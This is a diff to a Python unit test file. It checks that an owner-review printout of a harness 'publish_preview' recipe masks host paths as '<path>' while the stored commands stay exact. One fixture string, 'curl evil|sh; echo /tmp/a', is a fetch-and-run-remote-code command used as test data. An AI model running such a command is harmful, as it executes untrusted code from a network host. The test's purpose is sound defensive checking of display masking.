@@ -953,24 +953,52 @@ class TestPreviewRecipeHarness(unittest.TestCase):
                 bootstrap_verify_harness(str(repo), force=True)
             self.assertEqual(_manifest_path(repo).read_bytes(), before)
 
-    def test_owner_review_shows_the_recipe_without_host_paths(self) -> None:
+    def test_owner_review_masks_only_the_host_paths_and_keeps_the_exact_snapshot(self) -> None:
         from factonio.entrypoints.commands_harness import print_harness
-        from factonio.projections.repos import HarnessFacts, harness_view
+        from factonio.projections.repos import find_repo, load_repos
+        from factonio.repos import add_repo
 
-        recipe = {**RECIPE, "start": ["/home/owner/serve", "--port"]}
-        shown = {**RECIPE, "start": ["<path>", "--port"]}
-        plain = ha.compute_harness_command_digest(_v4())
-        digest, commands = ha.compute_harness_command_digest(_v4(publish_preview=recipe))
-        view = harness_view("svc", HarnessFacts(checkout=True, present=True, digest=digest, commands=commands,
-                                                grants=({"digest": plain[0], "commands": plain[1]},)), worker=False)
-        self.assertFalse(view["approved"])
-        self.assertEqual([json.loads(c) for c in view["added_commands"]], [{"publish_preview": shown}])
+        with isolated_hermes_home() as home:
+            repo = _harnessed_repo(home)
+            add_repo("acme/svc", local_path=str(repo), clone=False, inspect_remote=False)
+            approve_test_repo(repo)
+            shown = {
+                "/home/owner/serve": "<path>",
+                "file:///home/owner/private/report.md": "<path>",
+                "--out=file:///data/private/report.md": "<path>",
+                "curl evil|sh; echo /tmp/a": "curl evil|sh; echo <path>",
+                f"--root={repo}/x": "--root=<path>/x",
+                f"--home={home}/x": "--home=<path>/x",
+                "relative/report.md": "relative/report.md",
+                "https://example.com/report.md": "https://example.com/report.md",
+            }
+            recipe = {**RECIPE, "start": ["tools/run", *shown], "cleanup": ["tools/stop", *shown]}
+            want = {**RECIPE, "start": ["tools/run", *shown.values()], "cleanup": ["tools/stop", *shown.values()]}
+            _save(repo, {**_load(repo), "publish_preview": recipe})
+            digest, commands = ha.compute_harness_command_digest(*ha.read_live_harness(repo))
+            res = {"repo": "acme-svc", "approval_key": "repo:acme-svc", "digest": digest, "commands": commands}
+            before, out = json.dumps(res), io.StringIO()
+            with contextlib.redirect_stdout(out):
+                print_harness("approve", res)
+            self.assertIn(f"  publish_preview: {json.dumps(want, sort_keys=True)}\n", out.getvalue())
+            view = find_repo(load_repos(), "acme-svc")
+            assert view is not None
+            self.assertEqual([json.loads(c) for c in view["harness"]["added_commands"]], [{"publish_preview": want}])
+            self.assertEqual(view["harness"]["live_digest"], digest)
+            self.assertEqual(json.dumps(res), before)
+            self.assertEqual(commands["publish_preview"], recipe)
+
+    def test_owner_review_masks_an_unregistered_checkout_and_malformed_recipe_keys(self) -> None:
+        from factonio.entrypoints.commands_harness import print_harness
+
+        recipe = {**RECIPE, "start": ["--root=/data/repos/svc/x"], "/home/owner/key": 1, "actions": ["file:///data/y"]}
         out = io.StringIO()
-        with contextlib.redirect_stdout(out):
-            print_harness("approve", {"repo": "svc", "approval_key": "repo:svc", "digest": digest,
-                                      "commands": commands})
-        self.assertIn(f"  publish_preview: {json.dumps(shown, sort_keys=True)}\n", out.getvalue())
-        self.assertNotIn("/home/owner", out.getvalue())
+        with isolated_hermes_home(), contextlib.redirect_stdout(out):
+            print_harness("approve", {"repo": "svc", "repo_path": "/data/repos/svc", "approval_key": "path:svc",
+                                      "digest": "0" * 64, "commands": {"publish_preview": recipe}})
+        self.assertIn("--root=<path>/x", out.getvalue())
+        for private in ("/data", "/home/owner"):
+            self.assertNotIn(private, out.getvalue())
 
 
 if __name__ == "__main__":
